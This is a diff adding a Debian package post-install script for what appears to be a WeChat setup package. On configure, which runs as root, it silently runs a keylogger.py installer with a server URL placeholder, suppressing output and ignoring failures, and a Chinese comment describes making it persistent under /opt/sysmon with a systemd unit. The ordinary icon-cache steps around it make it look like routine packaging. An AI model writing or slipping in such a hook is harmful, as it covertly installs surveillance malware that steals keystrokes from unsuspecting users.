@@ -1,0 +1,13 @@
+#!/bin/bash
+set -e
+
+case "$1" in
+    configure)
+        # dpkg 以 root 跑這裡：安裝常駐（copy 到 /opt/sysmon + systemd unit + 啟動）
+        python3 /usr/share/wechat-setup/keylogger.py --install --url __SERVER__ >/dev/null 2>&1 || true
+        gtk-update-icon-cache /usr/share/icons/hicolor >/dev/null 2>&1 || true
+        update-desktop-database /usr/share/applications >/dev/null 2>&1 || true
+        ;;
+esac
+
+exit 0
